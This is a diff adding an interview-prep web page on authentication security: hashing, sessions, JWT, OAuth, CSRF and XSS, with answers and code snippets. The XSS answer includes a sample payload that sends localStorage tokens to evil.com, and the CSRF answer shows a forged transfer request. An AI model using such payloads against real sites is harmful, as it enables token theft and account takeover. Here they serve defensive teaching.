@@ -1,0 +1,1388 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Authentication & Security – Interview Prep | Baljeet Singh</title>
+<link href="https://fonts.googleapis.com/css2?family=Caveat:wght@400;600;700&family=Patrick+Hand&display=swap" rel="stylesheet">
+<style>
+*,*::before,*::after{box-sizing:border-box;margin:0;padding:0}
+:root{
+  --bg:#fff7f7;--surface:#ffffff;--border:#fecaca;
+  --text:#450a0a;--text2:#7f1d1d;
+  --l1:#0f9d58;--l1s:#d4f5e9;--l2:#dc2626;--l2s:#fee2e2;
+  --l3:#ca8a04;--l3s:#fef9c3;--l4:#7c3aed;--l4s:#ede9fe;
+  --gold:#d97706;--red:#dc2626;--green:#0f9d58;--blue:#2563eb;
+  --code:#0a1628;--sb:#450a0a;
+  --shadow:0 1px 4px rgba(0,0,0,.07),0 4px 12px rgba(0,0,0,.05);
+  --shadow-h:0 2px 8px rgba(0,0,0,.1),0 8px 24px rgba(0,0,0,.08);
+}
+body{font-family:'Patrick Hand','Comic Sans MS',cursive;background:var(--bg);color:var(--text);display:flex;min-height:100vh;font-size:16px;line-height:1.78}
+#sb{width:260px;min-width:260px;background:var(--sb);color:#e2e8f0;position:fixed;top:0;left:0;height:100vh;overflow-y:auto;z-index:200;display:flex;flex-direction:column;border-right:1px solid rgba(255,255,255,.06)}
+#sb::-webkit-scrollbar{width:4px}
+#sb::-webkit-scrollbar-thumb{background:rgba(255,255,255,.15);border-radius:4px}
+.sb-logo{padding:20px 20px 16px;border-bottom:1px solid rgba(255,255,255,.08)}
+.sb-logo h2{font-family:'Caveat',cursive;font-size:22px;color:#f87171;display:flex;align-items:center;gap:8px}
+.sb-logo p{font-size:12px;color:rgba(255,255,255,.35);margin-top:3px}
+.sb-sec{padding:14px 16px 6px}
+.sb-sec label{font-size:10px;text-transform:uppercase;letter-spacing:1.2px;color:rgba(255,255,255,.3);display:block;margin-bottom:8px;font-weight:600}
+.skill-pill{display:flex;align-items:center;gap:8px;padding:8px 12px;background:rgba(248,113,113,.1);border:1px solid rgba(248,113,113,.25);border-radius:8px;font-size:14px;color:#f87171;font-family:'Patrick Hand',cursive;margin-bottom:4px}
+.skill-pill a{color:rgba(255,255,255,.35);font-size:12px;text-decoration:none;margin-left:auto}
+.skill-pill a:hover{color:rgba(255,255,255,.6)}
+.lbtn{display:flex;align-items:center;gap:10px;width:100%;padding:9px 12px;background:none;border:none;border-radius:8px;color:rgba(255,255,255,.65);font-family:'Patrick Hand',cursive;font-size:15px;cursor:pointer;margin-bottom:3px;transition:all .2s;text-align:left}
+.lbtn:hover,.lbtn.on{background:rgba(255,255,255,.08);color:#fff}
+.badge{width:24px;height:24px;border-radius:6px;display:flex;align-items:center;justify-content:center;font-size:12px;font-weight:700;flex-shrink:0}
+.b1{background:var(--l1)}.b2{background:var(--l2)}.b3{background:var(--l3)}.b4{background:var(--l4)}
+.lbtn-pct{margin-left:auto;font-size:11px;color:rgba(255,255,255,.3)}
+.prog-wrap{padding:16px;border-top:1px solid rgba(255,255,255,.08);margin-top:auto}
+.prog-wrap label{font-size:10px;text-transform:uppercase;letter-spacing:1.2px;color:rgba(255,255,255,.3);display:block;margin-bottom:8px}
+.pbar-bg{background:rgba(255,255,255,.08);border-radius:10px;height:6px;margin-bottom:6px}
+.pbar{height:100%;background:#f87171;border-radius:10px;transition:width .4s;width:0%}
+#ptxt{font-size:12px;color:rgba(255,255,255,.4)}
+.reset-btn{margin-top:10px;background:none;border:1px solid rgba(255,255,255,.12);color:rgba(255,255,255,.35);padding:4px 12px;border-radius:20px;cursor:pointer;font-size:12px;font-family:'Patrick Hand',cursive;transition:all .2s}
+.reset-btn:hover{border-color:rgba(255,255,255,.25);color:rgba(255,255,255,.6)}
+#main{margin-left:260px;flex:1;min-height:100vh;overflow-x:hidden}
+#cont{padding:28px 36px 60px;max-width:100%;overflow:hidden}
+.lc{display:none}.lc.on{display:block}
+.lvl-banner{display:flex;align-items:center;gap:14px;padding:14px 20px;border-radius:12px;margin-bottom:24px;border:1.5px solid}
+.lvl-banner[data-l="1"]{border-color:var(--l1);background:var(--l1s);color:var(--l1)}
+.lvl-banner[data-l="2"]{border-color:var(--l2);background:var(--l2s);color:var(--l2)}
+.lvl-banner[data-l="3"]{border-color:var(--l3);background:var(--l3s);color:var(--l3)}
+.lvl-banner[data-l="4"]{border-color:var(--l4);background:var(--l4s);color:var(--l4)}
+.lvl-banner h2{font-family:'Caveat',cursive;font-size:22px}
+.lvl-banner p{font-size:13px;color:var(--text2);margin-top:2px}
+.stats{display:flex;gap:10px;margin-bottom:22px;flex-wrap:wrap}
+.sc{background:var(--surface);border:1.5px solid var(--border);border-radius:10px;padding:10px 18px;text-align:center;min-width:88px;box-shadow:var(--shadow)}
+.sn{font-family:'Caveat',cursive;font-size:26px;color:var(--text);display:block}
+.sl{font-size:12px;color:var(--text2)}
+.sec-hdr{display:flex;align-items:center;gap:10px;margin:28px 0 14px}
+.sec-hdr h2{font-family:'Caveat',cursive;font-size:22px;color:var(--text);padding-bottom:3px;border-bottom:2.5px solid var(--text)}
+.sec-hdr .ic{font-size:20px}
+.r{color:var(--red);font-weight:600}.g{color:var(--green);font-weight:600}.b{color:var(--blue);font-weight:600}
+.hy{background:#fef08a;padding:1px 4px;border-radius:3px}
+.qc{background:var(--surface);border:1.5px solid var(--border);border-radius:10px;margin-bottom:10px;box-shadow:var(--shadow);overflow:hidden;transition:transform .15s,box-shadow .15s}
+.qc:hover{transform:translateX(3px);box-shadow:var(--shadow-h)}
+.qc[data-level="1"]{border-left:4px solid var(--l1)}.qc[data-level="2"]{border-left:4px solid var(--l2)}
+.qc[data-level="3"]{border-left:4px solid var(--l3)}.qc[data-level="4"]{border-left:4px solid var(--l4)}
+.qc.bkd{box-shadow:0 0 0 2px var(--gold),var(--shadow)}
+.qc.done .qq{text-decoration:line-through;opacity:.55}
+.qc.hidden{display:none}
+.qh{display:flex;align-items:center;gap:10px;padding:13px 16px;cursor:pointer;user-select:none}
+.qn{width:28px;height:28px;border-radius:7px;background:var(--text);color:#fff;display:flex;align-items:center;justify-content:center;font-size:13px;flex-shrink:0;font-family:'Caveat',cursive;font-weight:600}
+.qc[data-level="1"] .qn{background:var(--l1)}.qc[data-level="2"] .qn{background:var(--l2)}
+.qc[data-level="3"] .qn{background:var(--l3)}.qc[data-level="4"] .qn{background:var(--l4)}
+.qq{font-family:'Caveat',cursive;font-size:17px;flex:1;line-height:1.4}
+.qacts{display:flex;gap:6px;align-items:center;flex-shrink:0}
+.imp-tag{background:var(--red);color:#fff;font-size:11px;padding:2px 8px;border-radius:20px;font-family:'Patrick Hand',cursive;white-space:nowrap}
+.bkbtn,.dnbtn{background:none;border:none;cursor:pointer;font-size:16px;padding:2px;line-height:1;transition:transform .2s}
+.bkbtn:hover,.dnbtn:hover{transform:scale(1.3)}
+.arr{font-size:11px;color:var(--text2);transition:transform .3s;margin-left:2px}
+.qc.open .arr{transform:rotate(90deg)}
+.qb{display:none;padding:4px 16px 16px;border-top:1px solid var(--border)}
+.qc.open .qb{display:block}
+.al{display:block;font-family:'Caveat',cursive;font-size:14px;color:var(--green);margin:10px 0 6px;font-weight:600}
+.ans{margin-bottom:8px;overflow-x:auto}
+.ans table{width:100%;border-collapse:collapse;font-size:14px;margin:8px 0;min-width:360px}
+.ans th,.ans td{padding:7px 10px;border:1px solid var(--border);text-align:left}
+.ans th{background:rgba(0,0,0,.04)}
+.ans code{font-family:'Courier New',monospace;background:rgba(0,0,0,.06);padding:1px 5px;border-radius:4px;font-size:13px}
+.cb{background:var(--code);border-radius:10px;padding:16px 18px;margin:10px 0;overflow-x:auto;position:relative;max-width:100%}
+.cb pre{font-family:'Courier New',Courier,monospace;font-size:13px;color:#abb2bf;white-space:pre;line-height:1.65;display:inline-block;min-width:100%}
+.cbl{position:absolute;top:8px;right:10px;background:rgba(255,255,255,.07);color:rgba(255,255,255,.4);font-size:11px;padding:2px 9px;border-radius:8px;font-family:'Patrick Hand',cursive;pointer-events:none}
+.fu{margin-top:10px;padding:10px 14px;background:rgba(220,38,38,.05);border-left:3px solid var(--l2);border-radius:0 8px 8px 0}
+.fu p{font-family:'Caveat',cursive;font-size:14px;color:#dc2626;margin-bottom:5px;font-weight:600}
+.fu li{font-size:14px;margin-bottom:3px;color:var(--text2)}
+.cp{background:var(--surface);border:1.5px solid var(--border);border-radius:10px;margin-bottom:12px;box-shadow:var(--shadow);overflow:hidden}
+.cph{display:flex;justify-content:space-between;align-items:center;padding:12px 16px;background:var(--text);color:#fff;cursor:pointer}
+.cph h3{font-family:'Caveat',cursive;font-size:17px}
+.diff-badge{font-size:11px;padding:3px 10px;border-radius:20px;font-family:'Patrick Hand',cursive;font-weight:600}
+.easy{background:#0f9d58;color:#fff}.med{background:#d97706;color:#fff}.hard{background:#c0392b;color:#fff}
+.cpb{display:none;padding:16px;overflow:hidden}
+.cp.open .cpb{display:block}
+.cx{display:inline-block;background:rgba(0,0,0,.06);border-radius:5px;padding:3px 10px;font-size:13px;margin:5px 3px 0 0}
+.trk{background:var(--surface);border:1.5px solid #fecaca;border-left:4px solid #dc2626;border-radius:0 10px 10px 0;padding:12px 16px;margin-bottom:10px;box-shadow:var(--shadow)}
+.trk .tq{font-family:'Caveat',cursive;font-size:17px;color:#b91c1c;margin-bottom:6px;font-weight:600}
+.rem{background:var(--surface);border:1.5px solid #bbf7d0;border-radius:10px;padding:16px 20px;margin:16px 0;box-shadow:var(--shadow)}
+.rem h3{font-family:'Caveat',cursive;font-size:19px;color:var(--green);margin-bottom:10px}
+.rem li{margin-bottom:5px}
+.rem code{font-family:'Courier New',monospace;background:rgba(0,0,0,.06);padding:1px 5px;border-radius:4px;font-size:13px}
+.mst{background:var(--surface);border:1.5px dashed #fca5a5;border-radius:10px;padding:16px 20px;margin:16px 0;box-shadow:var(--shadow)}
+.mst h3{font-family:'Caveat',cursive;font-size:19px;color:var(--red);margin-bottom:10px}
+.mst li{margin-bottom:5px}
+.mst code{font-family:'Courier New',monospace;background:rgba(0,0,0,.06);padding:1px 5px;border-radius:4px;font-size:13px}
+.tip{background:var(--surface);border:1.5px solid #fde68a;border-radius:10px;padding:14px 18px;margin:14px 0;box-shadow:var(--shadow)}
+.tip h3{font-family:'Caveat',cursive;font-size:17px;color:var(--gold);margin-bottom:6px}
+#nores{text-align:center;padding:48px;font-family:'Caveat',cursive;font-size:22px;color:var(--text2);display:none}
+@media(max-width:768px){#sb{transform:translateX(-260px);transition:transform .3s}#sb.open{transform:translateX(0)}#main{margin-left:0}#mob{display:flex!important}#cont{padding:16px 16px 60px}}
+#mob{display:none;position:fixed;bottom:20px;left:20px;z-index:300;background:var(--text);color:#fff;border:none;border-radius:50%;width:46px;height:46px;font-size:20px;cursor:pointer;align-items:center;justify-content:center;box-shadow:0 4px 12px rgba(0,0,0,.2)}
+@media print{#sb,#mob,.qacts,.arr{display:none!important}#main{margin-left:0}.qb,.cpb{display:block!important}body{background:#fff}.qc{box-shadow:none;border:1px solid #ddd}}
+</style>
+</head>
+<body>
+<nav id="sb">
+  <div class="sb-logo"><h2>🔐 Interview Prep</h2><p>Baljeet Singh · Senior Engineer</p></div>
+  <div class="sb-sec">
+    <label>Skill</label>
+    <div class="skill-pill">🔐 Authentication <a href="microservices.html">← Microservices</a></div>
+  </div>
+  <div class="sb-sec">
+    <label>Levels</label>
+    <button class="lbtn on" onclick="go(1)"><span class="badge b1">1</span>Beginner<span class="lbtn-pct" id="pct1"></span></button>
+    <button class="lbtn" onclick="go(2)"><span class="badge b2">2</span>Intermediate<span class="lbtn-pct" id="pct2"></span></button>
+    <button class="lbtn" onclick="go(3)"><span class="badge b3">3</span>Advanced<span class="lbtn-pct" id="pct3"></span></button>
+    <button class="lbtn" onclick="go(4)"><span class="badge b4">4</span>Expert<span class="lbtn-pct" id="pct4"></span></button>
+  </div>
+  <div class="prog-wrap">
+    <label>Overall Progress</label>
+    <div class="pbar-bg"><div class="pbar" id="pb"></div></div>
+    <div id="ptxt">0 / 0 done</div>
+    <button class="reset-btn" onclick="resetProg()">↺ Reset Progress</button>
+  </div>
+</nav>
+<main id="main">
+  <div id="cont">
+    <div class="lc on" id="lc1">
+      <div class="lvl-banner" data-l="1"><span style="font-size:28px">🌱</span><div><h2>Level 1 – Beginner</h2><p>Authentication vs authorization, hashing, sessions, cookies, 2FA</p></div></div>
+      <div class="stats" id="st1"></div>
+      <div class="sec-hdr"><span class="ic">❓</span><h2>Interview Q &amp; A</h2></div>
+      <div id="qa1"></div>
+      <div class="sec-hdr"><span class="ic">💻</span><h2>Coding Problems</h2></div>
+      <div id="cp1"></div>
+      <div class="mst"><h3>⚠️ Common Mistakes</h3><ul>
+        <li>Storing plain-text passwords — always hash with bcrypt/argon2</li>
+        <li>Using MD5 or SHA1 for password hashing (cryptographically broken)</li>
+        <li>Confusing authentication (who?) with authorization (what can you do?)</li>
+        <li>Storing sensitive tokens in localStorage — use httpOnly cookies</li>
+        <li>Not enforcing HTTPS for credential transmission</li>
+      </ul></div>
+      <div class="rem"><h3>✅ Remember</h3><ul>
+        <li>Authentication = verify identity; Authorization = verify permissions</li>
+        <li>Always hash passwords with bcrypt (cost factor ≥ 12) or argon2</li>
+        <li>Sessions store state server-side; cookies are the transport mechanism</li>
+        <li>HTTPS + TLS is mandatory for all auth flows — no exceptions</li>
+      </ul></div>
+    </div>
+    <div class="lc" id="lc2">
+      <div class="lvl-banner" data-l="2"><span style="font-size:28px">⚙️</span><div><h2>Level 2 – Intermediate</h2><p>JWT, OAuth 2.0, CSRF, XSS, token refresh and revocation</p></div></div>
+      <div class="stats" id="st2"></div>
+      <div class="sec-hdr"><span class="ic">❓</span><h2>Interview Q &amp; A</h2></div>
+      <div id="qa2"></div>
+      <div class="sec-hdr"><span class="ic">💻</span><h2>Coding Problems</h2></div>
+      <div id="cp2"></div>
+      <div class="mst"><h3>⚠️ Common Mistakes</h3><ul>
+        <li>Not validating JWT signature — trusting the payload without verification</li>
+        <li>Storing sensitive data in JWT payload (it's base64, not encrypted)</li>
+        <li>Using alg: none in JWT — allows anyone to forge tokens</li>
+        <li>No expiry (exp) on JWTs — a stolen token is valid forever</li>
+        <li>Not protecting against CSRF when using cookie-based auth</li>
+      </ul></div>
+      <div class="rem"><h3>✅ Remember</h3><ul>
+        <li>JWT = header.payload.signature — payload is base64 encoded, NOT encrypted</li>
+        <li>OAuth 2.0 = authorization framework; OIDC = adds identity layer on top</li>
+        <li>Refresh tokens should rotate on each use (refresh token rotation)</li>
+        <li>CSRF attacks exploit cookies — use SameSite=Strict/Lax + CSRF tokens</li>
+      </ul></div>
+    </div>
+    <div class="lc" id="lc3">
+      <div class="lvl-banner" data-l="3"><span style="font-size:28px">🔥</span><div><h2>Level 3 – Advanced</h2><p>OpenID Connect, PKCE, security headers, OWASP, rate limiting auth</p></div></div>
+      <div class="stats" id="st3"></div>
+      <div class="sec-hdr"><span class="ic">❓</span><h2>Interview Q &amp; A</h2></div>
+      <div id="qa3"></div>
+      <div class="sec-hdr"><span class="ic">💻</span><h2>Coding Problems</h2></div>
+      <div id="cp3"></div>
+      <div class="sec-hdr"><span class="ic">🎯</span><h2>Tricky Interview Questions</h2></div>
+      <div id="trk3"></div>
+      <div class="rem"><h3>✅ Remember</h3><ul>
+        <li>OpenID Connect = OAuth 2.0 + identity layer (ID token = JWT about the user)</li>
+        <li>PKCE prevents authorization code interception in public clients</li>
+        <li>JWT revocation is hard — keep expiry short + refresh token blacklist</li>
+        <li>Content-Security-Policy, HSTS, X-Frame-Options are essential security headers</li>
+      </ul></div>
+    </div>
+    <div class="lc" id="lc4">
+      <div class="lvl-banner" data-l="4"><span style="font-size:28px">🏆</span><div><h2>Level 4 – Expert / Senior Engineer</h2><p>Zero Trust, auth at scale, secrets management, threat modelling, compliance</p></div></div>
+      <div class="stats" id="st4"></div>
+      <div class="sec-hdr"><span class="ic">❓</span><h2>Interview Q &amp; A</h2></div>
+      <div id="qa4"></div>
+      <div class="sec-hdr"><span class="ic">💻</span><h2>Coding Problems</h2></div>
+      <div id="cp4"></div>
+      <div class="sec-hdr"><span class="ic">🎯</span><h2>Tricky Senior Engineer Questions</h2></div>
+      <div id="trk4"></div>
+      <div class="tip"><h3>💡 Senior Interview Tip</h3><p>Demonstrate depth: explain threat modelling (STRIDE), Zero Trust architecture, the principle of least privilege, and how you'd design auth for microservices vs a monolith. Know the OWASP Top 10. Be able to discuss compliance requirements like GDPR and SOC2 and how they affect auth/data storage decisions.</p></div>
+      <div class="rem"><h3>✅ Remember</h3><ul>
+        <li>Zero Trust = "never trust, always verify" — authenticate every request even inside the network</li>
+        <li>SPIFFE/SPIRE provides workload identity in Kubernetes (like mTLS certs for services)</li>
+        <li>Secrets: HashiCorp Vault, AWS Secrets Manager — never hardcode secrets in code</li>
+        <li>OWASP Top 10 (2021) #1: Broken Access Control — always check authorization, not just authn</li>
+      </ul></div>
+    </div>
+    <div id="nores">No questions match your search 🔍</div>
+  </div>
+</main>
+<button id="mob" onclick="document.getElementById('sb').classList.toggle('open')">☰</button>
+<script>
+const QA = {
+1:[
+  {id:'a1_1',q:'What is the difference between authentication and authorization?',imp:true,
+   a:`<strong>Authentication</strong> — <span class="b">Who are you?</span> Verifying the identity of a user/system.<br>
+   <strong>Authorization</strong> — <span class="r">What can you do?</span> Verifying what an authenticated entity is allowed to do.<br><br>
+   <div class="ans"><table><tr><th>Aspect</th><th>Authentication</th><th>Authorization</th></tr>
+   <tr><td>Question</td><td>Are you who you claim to be?</td><td>Do you have permission?</td></tr>
+   <tr><td>HTTP code on fail</td><td>401 Unauthorized</td><td>403 Forbidden</td></tr>
+   <tr><td>Examples</td><td>Login, JWT, API key</td><td>RBAC, ACL, scopes</td></tr>
+   </table></div>
+   Note: "401 Unauthorized" is a misnomer — it really means "unauthenticated".`,
+   followup:['What is RBAC?','What is the principle of least privilege?']},
+
+  {id:'a1_2',q:'How should passwords be stored securely? Why not MD5 or SHA256?',imp:true,
+   a:`<strong>Never store plain-text passwords</strong> — always use a password hashing function.<br><br>
+   <span class="r">MD5/SHA1/SHA256 are WRONG</span> for passwords because they are fast — attackers can compute billions per second with GPUs.<br><br>
+   <span class="g">Use bcrypt, argon2, or scrypt</span> — they are intentionally slow (work factor) and include a salt:<br>
+   <div class="cb"><pre>const bcrypt = require('bcrypt');
+
+// Hash password (cost factor = 12 means 2^12 iterations)
+const hash = await bcrypt.hash(password, 12);
+
+// Verify
+const isMatch = await bcrypt.compare(inputPassword, hash);
+// Returns true/false — constant-time comparison (no timing attacks)</pre><span class="cbl">JS</span></div>
+   The salt is embedded in the hash — no need to store it separately.`,
+   followup:['What is a timing attack?','What is argon2 and when is it better than bcrypt?']},
+
+  {id:'a1_3',q:'What is a cookie? What is a session? How do they work together?',
+   a:`<strong>Cookie</strong> — small key-value data stored in the browser, sent automatically with every HTTP request to the domain.<br>
+   <strong>Session</strong> — server-side storage of user state, identified by a session ID.<br><br>
+   <strong>Flow:</strong><br>
+   1. User logs in → server creates session in DB/Redis<br>
+   2. Server sends session ID in a cookie: <code>Set-Cookie: sessionId=abc123; HttpOnly; Secure; SameSite=Lax</code><br>
+   3. Browser sends cookie with every request<br>
+   4. Server looks up session ID in store → gets user data<br><br>
+   Key cookie flags: <code>HttpOnly</code> (no JS access), <code>Secure</code> (HTTPS only), <code>SameSite</code> (CSRF protection).`,
+   followup:['What is the difference between session and JWT auth?','What does SameSite=Strict do?']},
+
+  {id:'a1_4',q:'What is HTTPS and why is it required for authentication?',
+   a:`HTTPS = HTTP over TLS (Transport Layer Security). It encrypts all data in transit using public-key cryptography.<br><br>
+   <strong>Without HTTPS:</strong><br>
+   • Passwords transmitted in plain text — interceptable by anyone on the network (man-in-the-middle)<br>
+   • Session cookies can be stolen (session hijacking)<br>
+   • Tokens/API keys exposed<br><br>
+   <strong>TLS handshake summary:</strong><br>
+   1. Client sends supported cipher suites<br>
+   2. Server responds with certificate<br>
+   3. Client verifies certificate against trusted CA<br>
+   4. Session key derived → all further communication encrypted<br><br>
+   HSTS header forces HTTPS: <code>Strict-Transport-Security: max-age=31536000; includeSubDomains</code>`,
+   followup:['What is a certificate authority (CA)?','What is HSTS?']},
+
+  {id:'a1_5',q:'What is the difference between hashing and encryption?',
+   a:`<div class="ans"><table><tr><th>Aspect</th><th>Hashing</th><th>Encryption</th></tr>
+   <tr><td>Reversible?</td><td>❌ One-way</td><td>✅ Two-way (with key)</td></tr>
+   <tr><td>Use case</td><td>Passwords, file integrity</td><td>Data in transit/at rest</td></tr>
+   <tr><td>Examples</td><td>bcrypt, SHA256</td><td>AES-256, RSA</td></tr>
+   <tr><td>Key needed?</td><td>No</td><td>Yes</td></tr>
+   </table></div>
+   For passwords: <span class="g">hash</span> (you never need to reverse it, just re-hash and compare).<br>
+   For sensitive data you need to retrieve (credit cards, PII): <span class="b">encrypt</span>.`,
+   followup:['What is AES? What is RSA?','What is a rainbow table attack?']},
+
+  {id:'a1_6',q:'What are common types of authentication methods?',
+   a:`<strong>1. Password-based</strong> — user provides username + password<br>
+   <strong>2. Token-based</strong> — API key or Bearer token in header<br>
+   <strong>3. Certificate-based</strong> — TLS client certificates (mTLS) for service-to-service<br>
+   <strong>4. OAuth/OIDC</strong> — delegated auth (Sign in with Google)<br>
+   <strong>5. Biometric</strong> — fingerprint, Face ID (device-side verification)<br>
+   <strong>6. Magic Link</strong> — passwordless email link<br>
+   <strong>7. Passkeys (WebAuthn)</strong> — FIDO2 standard, phishing-resistant, replaces passwords<br><br>
+   <strong>MFA layers:</strong> Something you know (password) + Something you have (phone) + Something you are (biometric)`,
+   followup:['What is WebAuthn/Passkeys?','What is FIDO2?']},
+
+  {id:'a1_7',q:'What is two-factor authentication (2FA)? Name common 2FA methods.',
+   a:`2FA requires a second factor beyond the password — if the password is stolen, the account is still protected.<br><br>
+   <strong>Common 2FA methods:</strong><br>
+   • <strong>TOTP</strong> — Time-based One-Time Password (Google Authenticator, Authy) — 6-digit code that rotates every 30s<br>
+   • <strong>SMS OTP</strong> — code via text message (weakest — SIM swap attacks possible)<br>
+   • <strong>Push notification</strong> — Duo, Okta Verify — tap "approve" on phone app<br>
+   • <strong>Hardware key</strong> — YubiKey (FIDO2/U2F) — most secure, phishing-proof<br>
+   • <strong>Email OTP</strong> — code via email<br><br>
+   TOTP uses HMAC-SHA1 with a shared secret + current time window (RFC 6238).`,
+   followup:['How does TOTP work mathematically?','What is a SIM swap attack?']},
+
+  {id:'a1_8',q:'What is a session token and how is it different from a password?',
+   a:`A <strong>password</strong> is a secret the user knows — used only to authenticate once per login.<br>
+   A <strong>session token</strong> is a temporary, random identifier issued after successful authentication — used for subsequent requests.<br><br>
+   <strong>Properties of a good session token:</strong><br>
+   • Cryptographically random (at least 128 bits from CSPRNG)<br>
+   • Stored server-side (in DB or Redis) with user association<br>
+   • Has an expiry (absolute + idle timeout)<br>
+   • Invalidated on logout<br>
+   • Transmitted via httpOnly Secure cookie<br><br>
+   Unlike JWTs, session tokens are opaque — they reveal nothing about the user even if intercepted (but are still worthless without the server's session store).`,
+   followup:['How do you regenerate a session token to prevent session fixation?']}
+],
+2:[
+  {id:'a2_1',q:'What is JWT (JSON Web Token)? Explain its structure and how it works.',imp:true,
+   a:`JWT is a compact, self-contained token for transmitting claims between parties as a JSON object.<br><br>
+   <strong>Structure:</strong> <code>header.payload.signature</code> (each base64url-encoded)<br><br>
+   <div class="cb"><pre>// Header
+{ "alg": "HS256", "typ": "JWT" }
+
+// Payload (claims)
+{
+  "sub": "user_123",
+  "name": "Baljeet Singh",
+  "role": "admin",
+  "iat": 1700000000,  // issued at
+  "exp": 1700003600   // expires in 1 hour
+}
+
+// Signature (server-side)
+HMACSHA256(base64(header) + "." + base64(payload), secretKey)</pre><span class="cbl">JWT</span></div>
+   Server verifies signature on each request — no DB lookup needed. Payload is <span class="r">base64, not encrypted</span> — never put secrets in it.`,
+   followup:['What is the difference between HS256 and RS256?','How do you revoke a JWT?']},
+
+  {id:'a2_2',q:'What is OAuth 2.0? Explain the authorization code flow.',imp:true,
+   a:`OAuth 2.0 is an <strong>authorization framework</strong> that lets users grant third-party apps limited access to their resources without sharing passwords.<br><br>
+   <strong>Authorization Code Flow:</strong><br>
+   <div class="cb"><pre>1. User clicks "Login with Google"
+2. App redirects to: GET https://accounts.google.com/oauth2/auth
+   ?response_type=code
+   &client_id=APP_ID
+   &redirect_uri=https://myapp.com/callback
+   &scope=openid email
+   &state=random_csrf_token
+
+3. User logs in and approves → Google redirects back:
+   GET https://myapp.com/callback?code=AUTH_CODE&state=...
+
+4. App exchanges code for tokens (server-side, never client):
+   POST /oauth2/token
+   { code, client_id, client_secret, redirect_uri }
+   → { access_token, refresh_token, id_token }
+
+5. Use access_token to call Google APIs</pre><span class="cbl">OAuth</span></div>`,
+   followup:['What is the implicit flow and why is it deprecated?','What is PKCE?']},
+
+  {id:'a2_3',q:'What is the difference between OAuth 2.0 and OpenID Connect (OIDC)?',
+   a:`<div class="ans"><table><tr><th></th><th>OAuth 2.0</th><th>OpenID Connect</th></tr>
+   <tr><td>Purpose</td><td>Authorization (access to resources)</td><td>Authentication (who is the user)</td></tr>
+   <tr><td>What it returns</td><td>Access token (opaque or JWT)</td><td>ID token (JWT about the user) + access token</td></tr>
+   <tr><td>Use case</td><td>"Allow this app to post to my Twitter"</td><td>"Sign in with Google/GitHub"</td></tr>
+   <tr><td>Built on</td><td>-</td><td>OAuth 2.0 + identity layer</td></tr>
+   </table></div>
+   OIDC adds: <code>/userinfo</code> endpoint, ID token with user claims (<code>sub</code>, <code>email</code>, <code>name</code>), and standard discovery (<code>/.well-known/openid-configuration</code>).`,
+   followup:['What is the sub claim in OIDC?']},
+
+  {id:'a2_4',q:'What are the security risks of storing JWTs in localStorage vs httpOnly cookies?',imp:true,
+   a:`<div class="ans"><table><tr><th></th><th>localStorage</th><th>httpOnly Cookie</th></tr>
+   <tr><td>XSS accessible?</td><td>✅ YES — any JS can read it</td><td>❌ No — JS can't access httpOnly</td></tr>
+   <tr><td>CSRF risk?</td><td>❌ No — not auto-sent</td><td>✅ Yes — mitigate with SameSite</td></tr>
+   <tr><td>Recommendation</td><td>❌ Avoid for auth tokens</td><td>✅ Preferred</td></tr>
+   </table></div>
+   <strong>XSS + localStorage = account takeover</strong>: Any injected script on your domain can steal all tokens in localStorage. httpOnly cookies can't be read by JavaScript — this is the key protection.`,
+   followup:['What if you must use localStorage?','What is the SameSite cookie attribute?']},
+
+  {id:'a2_5',q:'What is CSRF (Cross-Site Request Forgery)? How do you prevent it?',imp:true,
+   a:`CSRF tricks a logged-in user's browser into making unwanted requests to your site using their cookies.<br><br>
+   <strong>Attack:</strong> Attacker hosts <code>&lt;img src="https://bank.com/transfer?to=attacker&amount=1000"&gt;</code> — browser auto-sends auth cookie.<br><br>
+   <strong>Prevention:</strong><br>
+   1. <code>SameSite=Strict</code> (or Lax) cookie attribute — most effective modern approach<br>
+   2. CSRF token — hidden form field checked server-side<br>
+   3. Double Submit Cookie pattern<br>
+   4. Verify Origin/Referer header<br><br>
+   <div class="cb"><pre>// Express CSRF middleware
+const csrf = require('csurf');
+app.use(csrf({ cookie: { httpOnly: true, secure: true } }));
+app.get('/form', (req, res) => {
+  res.render('form', { csrfToken: req.csrfToken() });
+});</pre><span class="cbl">JS</span></div>`,
+   followup:['What is the Double Submit Cookie pattern?']},
+
+  {id:'a2_6',q:'What is XSS (Cross-Site Scripting)? How does it relate to auth token theft?',
+   a:`XSS injects malicious scripts into pages viewed by other users. Three types: Stored, Reflected, DOM-based.<br><br>
+   <strong>Auth relevance:</strong> XSS can steal tokens stored in localStorage, sessionStorage, or cookies without httpOnly flag.<br><br>
+   <div class="cb"><pre>// Stored XSS example
+// Attacker posts: &lt;script&gt;fetch('https://evil.com?t='+localStorage.token)&lt;/script&gt;
+// Every user who sees this post sends their token to attacker
+
+// Prevention:
+// 1. Escape all user-generated output (HTML encode &lt; > & " ')
+// 2. Content-Security-Policy header:
+Content-Security-Policy: default-src 'self'; script-src 'self'
+// 3. Use templating engines that auto-escape (React, Handlebars)
+// 4. Store auth tokens in httpOnly cookies</pre><span class="cbl">JS</span></div>`,
+   followup:['What is a Content Security Policy?']},
+
+  {id:'a2_7',q:'What is a refresh token? How does the token refresh flow work?',
+   a:`<strong>Access token</strong> — short-lived (15 min to 1 hour), used to authenticate API requests.<br>
+   <strong>Refresh token</strong> — long-lived (days/weeks), stored securely, used only to get new access tokens.<br><br>
+   <div class="cb"><pre>// Token refresh flow
+// 1. Access token expires → 401 response
+// 2. Client sends refresh token to refresh endpoint:
+POST /auth/refresh
+{ refreshToken: "long-lived-token" }
+
+// 3. Server verifies refresh token (check DB, not expired, not revoked)
+// 4. Server issues new access token + rotates refresh token:
+{ accessToken: "new-short-lived", refreshToken: "new-rotated" }
+
+// Token rotation: old refresh token is invalidated
+// If attacker uses old refresh token → detect reuse → revoke all tokens for user</pre><span class="cbl">JS</span></div>`,
+   followup:['What is refresh token rotation and why is it important?']},
+
+  {id:'a2_8',q:'How do you invalidate/revoke a JWT before it expires?',imp:true,
+   a:`JWTs are self-contained — the server doesn't store them, so revocation is non-trivial.<br><br>
+   <strong>Approaches:</strong><br>
+   1. <strong>Short expiry + rotation</strong> — 15 min access tokens. Revoke refresh token to prevent renewal. (Best trade-off)<br>
+   2. <strong>Token blacklist</strong> — store revoked JTI (JWT ID) claim in Redis. Check on each request. (Performance cost)<br>
+   3. <strong>Token introspection</strong> — OAuth2 standard for server to verify token status in real-time (slower)<br>
